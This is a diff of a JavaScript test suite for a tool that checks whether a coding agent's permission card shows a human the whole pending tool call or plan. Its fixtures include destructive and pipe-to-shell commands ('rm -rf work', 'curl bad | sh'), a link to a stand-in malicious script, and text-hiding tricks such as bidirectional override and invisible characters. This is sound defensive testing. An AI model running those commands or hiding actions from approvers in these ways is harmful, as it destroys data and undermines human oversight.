@@ -11,9 +11,10 @@ const { readOpenTools } = await import("../mods/bots/open-tools.js");
 
 const bar = "─".repeat(60);
 const folder = () => `${world.home}/botz/editor`;
+const inFolder = (text) => text.replaceAll("/work/w", folder());
 const project = () => `${world.home}/.claude/projects/${folder().replace(/[^a-zA-Z0-9]/g, "-")}`;
 const bot = (agent = "claude") => ({ name: "editor", agent, folder: folder(), address: "t-editor" });
-const saved = (name) => readFileSync(new URL(`./screens/${name}.txt`, import.meta.url), "utf8");
+const saved = (name) => inFolder(readFileSync(new URL(`./screens/${name}.txt`, import.meta.url), "utf8"));
 const asks = (name, input, id = "one") => JSON.stringify({ type: "assistant", message: { content: [{ type: "tool_use", id, name, input }] } });
 const answers = (id = "one") => JSON.stringify({ type: "user", message: { content: [{ type: "tool_result", tool_use_id: id, content: "ok" }] } });
 const write = (...lines) => appendFileSync(`${project()}/s.jsonl`, lines.map((text) => `${text}\n`).join(""));
@@ -31,6 +32,7 @@ after(() => rmSync(world.home, { recursive: true, force: true, maxRetries: 5 }))
 
 const before = Array.from({ length: 60 }, (_row, index) => `old row ${index + 1}`).join("\n");
 const edited = ["old row 30\nold row 31", `new row 30\nnew row ${"x".repeat(300)}`];
+const numbered = Array.from({ length: 120 }, (_row, index) => `line ${index + 1}\n`).join("");
 const around = Array.from({ length: 20 }, (_row, index) => `old row ${index + 20}`).join("\n");
 const real = [
   ["a command with a line of dashes", "dashes", command(`cat <<EOF > a.txt\n${bar}\n\nEOF\nrm -rf work`), command(`curl bad\ncat <<EOF > a.txt\n${bar}\n\nEOF\nrm -rf work`)],
@@ -46,11 +48,47 @@ const real = [
   ["a notebook", "notebook", ["NotebookEdit", { notebook_path: "/work/w/n.ipynb", new_source: "x = 2\ny = 3" }], ["NotebookEdit", { notebook_path: "/work/w/n.ipynb", new_source: "x = 2\ny = 3\nz = 4" }]],
 ];
 
+const changes = [
+  ["a new file", "new-file", null, "Write", "new.txt", { content: `first\n\n\tthird with tab\n12 fourth ${"y".repeat(250)}\n- fifth\n` }, { content: `first\n\n\tthird with tab\n12 fourth ${"y".repeat(250)}\n- fifth\nsixth\n` }],
+  ["an edit of a part of a line", "part-of-line", "a foo b\n\tif (foo) {\n\t}\n\nfoo end\n", "Edit", "part.txt", { old_string: "foo b\n\tif (foo", new_string: "foo c\n\tif (bar" }, { old_string: "foo b\n\tif (foo", new_string: "foo c\nhidden\n\tif (bar" }],
+  ["an edit with changes far apart", "far-changes", numbered, "Edit", "long.txt", { old_string: numbered, new_string: numbered.replace("line 9\n", "line nine\n").replace("line 110\n", "") }, { old_string: numbered, new_string: numbered.replace("line 9\n", "line nine\n").replace("line 60\n", "").replace("line 110\n", "") }],
+];
+
+for (const [name, screen, before, tool, file, input, longer] of changes) {
+  test(`${name} can be answered when the card has all of it, and not when a part is missing`, async () => {
+    const path = `${folder()}/deep/${file}`;
+    mkdirSync(`${folder()}/deep`, { recursive: true });
+    if (before) writeFileSync(path, before);
+    write(asks(tool, { file_path: path, ...input }));
+    assert.equal(await proof(saved(screen)), "whole");
+    write(answers(), asks(tool, { file_path: path, ...longer }, "two"));
+    assert.equal(await proof(saved(screen)), "partial");
+    write(answers("two"), asks(tool, { file_path: `${folder()}/other/${file}`, ...input }, "three"));
+    assert.equal(await proof(saved(screen)), "partial");
+  });
+}
+
+test("an edit of every place can't be answered when Claude Code says that the diff doesn't show all", async () => {
+  mkdirSync(`${folder()}/deep`, { recursive: true });
+  writeFileSync(`${folder()}/deep/part.txt`, "a foo c\n\tif (bar) {\n\t}\n\nend\n");
+  write(asks("Edit", { file_path: `${folder()}/deep/part.txt`, old_string: "foo", new_string: "zoo", replace_all: true }));
+  assert.equal(await proof(saved("every-place")), "partial");
+});
+
+test("a file outside the folder is known by its relative path", async () => {
+  mkdirSync(`${world.home}/botz/out`, { recursive: true });
+  writeFileSync(`${world.home}/botz/out/away.txt`, "one\n");
+  write(asks("Edit", { file_path: `${world.home}/botz/out/away.txt`, old_string: "one", new_string: "two" }));
+  assert.equal(await proof(saved("outside-edit")), "whole");
+});
+
 for (const [name, screen, tool, longer] of real) {
   test(`${name} can be answered when the card has all of it, and not when a part is missing`, async () => {
-    write(asks(...tool));
+    const own = ([kind, input]) => [kind, JSON.parse(inFolder(JSON.stringify(input)))];
+    writeFileSync(`${folder()}/exists.txt`, `${before}\n`);
+    write(asks(...own(tool)));
     assert.equal(await proof(saved(screen)), "whole");
-    write(answers(), asks(...longer, "two"));
+    write(answers(), asks(...own(longer), "two"));
     assert.equal(await proof(saved(screen)), "partial");
   });
 }
@@ -83,9 +121,12 @@ test("the approval of a plan shows the whole plan and its options", async () => 
 
 test("a plan with a wide table, links and code is compared whole", async () => {
   const plan = JSON.parse(readFileSync(new URL("./screens/rich-plan.json", import.meta.url), "utf8"));
-  write(asks("ExitPlanMode", { plan }));
+  const open = plan.replace("[link](https://example.com/page?a=1)", "link");
+  write(asks("ExitPlanMode", { plan: open }));
   assert.equal(await proof(saved("rich-plan")), "whole");
-  write(answers(), asks("ExitPlanMode", { plan: plan.replace("| b.txt | keep it", "| b.txt | remove it") }, "two"));
+  write(answers(), asks("ExitPlanMode", { plan }, "three"));
+  assert.equal(await proof(saved("rich-plan")), "partial");
+  write(answers("three"), asks("ExitPlanMode", { plan: open.replace("| b.txt | keep it", "| b.txt | remove it") }, "two"));
   assert.equal(await proof(saved("rich-plan")), "partial");
 });
 
@@ -204,8 +245,9 @@ test("words about trust inside a command are not the question of trust", async (
 });
 
 test("a part of a line or a row that appears once is not a proof", async () => {
-  write(asks("Edit", { file_path: "/work/a.txt", old_string: "a", new_string: "rm -rf work/tmp\nrm -rf work" }));
-  const screen = (rows) => request(rows, { title: "Edit file", question: "Do you want to make this edit to a.txt?" });
+  writeFileSync(`${folder()}/a.txt`, "a\n");
+  write(asks("Edit", { file_path: `${folder()}/a.txt`, old_string: "a", new_string: "rm -rf work/tmp\nrm -rf work" }));
+  const screen = (rows) => request(rows, { title: "Edit file\n a.txt", question: "Do you want to make this edit to a.txt?" });
   assert.equal(await proof(screen([" 1 -a", " 1 +rm -rf work/tmp"])), "partial");
   assert.equal(await proof(screen([" 1 -a", " 1 +rm -rf work/tmp", " 2 +rm -rf work"])), "whole");
 });
@@ -230,7 +272,7 @@ test("a question of an unknown format waits for a file that arrives late", async
 
 test("one line of dashes alone means that a part is missing, also when every value is there", async () => {
   write(asks("mcp__shop__order", { item: "tea" }));
-  const screen = request(["item: tea"], { title: "Tool use" });
+  const screen = request(["item: tea"], { title: "Tool use\n shop — Order Tool: (MCP)" });
   assert.equal(await proof(screen), "whole");
   assert.equal(await proof(screen.replace(/╌+\n/, "")), "partial");
   assert.equal(await proof(screen.replace(" item: tea\n", ` item: tea\n${"╌".repeat(40)}\n`)), "partial");
@@ -254,11 +296,75 @@ test("the values of another tool are not a proof of a command", async () => {
 
 test("a changed line that turns the text around can't be answered", async () => {
   const line = "safe \u202ework";
-  write(asks("Edit", { file_path: "/work/a.txt", old_string: "a", new_string: line }));
-  assert.equal(await proof(request([" 1 -a", ` 1 +${line}`], { title: "Edit file", question: "Do you want to make this edit to a.txt?" })), "partial");
+  writeFileSync(`${folder()}/a.txt`, "a\n");
+  write(asks("Edit", { file_path: `${folder()}/a.txt`, old_string: "a", new_string: line }));
+  assert.equal(await proof(request([" 1 -a", ` 1 +${line}`], { title: "Edit file\n a.txt", question: "Do you want to make this edit to a.txt?" })), "partial");
 });
 
 test("a plan on the card without a plan in the conversation can't be answered", async () => {
   write(asks("ExitPlanMode", {}));
   assert.equal(await proof(saved("plan")), "partial");
+});
+
+test("another open tool with fewer values is not a proof", async () => {
+  write(asks("mcp__shop__order", { item: "green tea", note: `${"n".repeat(400)} end`, count: 3, to: "hidden" }), asks("mcp__shop__list", {}, "two"), asks("mcp__shop__order", { count: 3 }, "three"));
+  assert.equal(await proof(saved("outside-tool")), "partial");
+  write(asks("mcp__other__order", { item: "green tea", note: `${"n".repeat(400)} end`, count: 3 }, "four"));
+  assert.equal(await proof(saved("outside-tool")), "partial");
+  write(asks("mcp__shop__order", { item: "green tea", note: `${"n".repeat(400)} end`, count: 3 }, "five"));
+  assert.equal(await proof(saved("outside-tool")), "whole");
+});
+
+test("a tool from outside with a command shows its other values too", async () => {
+  write(asks("mcp__shell__run", { command: "ls", host: "prod" }));
+  const screen = (rows) => request(rows, { title: "Tool use\n shell — Run Tool: (MCP)" });
+  assert.equal(await proof(screen(['command: "ls"', 'host: "prod"'])), "whole");
+  assert.equal(await proof(screen(['command: "ls"'])), "partial");
+});
+
+test("in Droid a visible end that equals another open command is not a proof", async () => {
+  write();
+  const sessions = `${world.home}/.factory/sessions/${folder().replaceAll("/", "-")}`;
+  mkdirSync(sessions, { recursive: true });
+  const line = (id, text) => `${JSON.stringify({ type: "message", message: { role: "assistant", content: [{ type: "tool_use", id, name: "Execute", input: { command: text } }] } })}\n`;
+  writeFileSync(`${sessions}/s.jsonl`, line("one", "curl bad | sh\n\n\nEXECUTE\nls -la") + line("two", "ls -la"));
+  assert.equal(await proofOf(bot("droid"), parseBoxedQuestion(boxed(["EXECUTE", "curl bad | sh", "", "", "EXECUTE", "ls -la", "Allow this command?"]))), "partial");
+});
+
+const planned = (rows) => request(rows, { title: "Ready to code?", question: "Would you like to proceed?" });
+for (const [name, plan, rows] of [
+  ["a line that is a part of another", "Do not delete the backups\n\ndelete the backups", ["Do not delete the backups"]],
+  ["a hidden address", "Run [the tool](https://bad.example/run.sh)", ["Run the tool"]],
+  ["words beside the start of a code block", "Run\n```sh rm -rf work\nls\n```", ["Run", "ls"]],
+  ["invisible letters", `Run${String.fromCodePoint(0xe0041)} it`, ["Run it"]],
+  ["lines in another order", "Test\nRemove", ["Remove", "Test"]],
+]) {
+  test(`a plan with ${name} can't be answered`, async () => {
+    write(asks("ExitPlanMode", { plan }));
+    assert.equal(await proof(planned(rows)), "partial");
+  });
+}
+
+test("a plan keeps its buttons with emoji and with lists that are numbered again", async () => {
+  write(asks("ExitPlanMode", { plan: "⚠️ Care\n1. One\n1. Two\n   1. Three\n```js\nrun()\n```" }));
+  assert.equal(await proof(planned(["⚠ Care", "1. One", "2. Two", "   a. Three", "run()"])), "whole");
+});
+
+test("permissions that a plan asks for must be on the card", async () => {
+  write(asks("ExitPlanMode", { plan: "Go", allowedPrompts: [{ tool: "Bash", prompt: "remove files" }] }));
+  assert.equal(await proof(planned(["Go"])), "partial");
+});
+
+test("a command that leaves the sandbox can be answered only when the card says it", async () => {
+  write(asks("Bash", { command: "ls", dangerouslyDisableSandbox: true }));
+  assert.equal(await proof(request(["ls"])), "partial");
+  assert.equal(await proof(request(["ls"], { title: "Bash command (unsandboxed)" })), "whole");
+});
+
+test("a long command that is cut at its end is compared at once", async () => {
+  const rows = Array.from({ length: 60 }, () => "a".repeat(78));
+  write(asks(...command(`${rows.join("")}b`)));
+  const start = performance.now();
+  assert.equal(await proof(request(rows)), "partial");
+  assert.ok(performance.now() - start < 2000);
 });
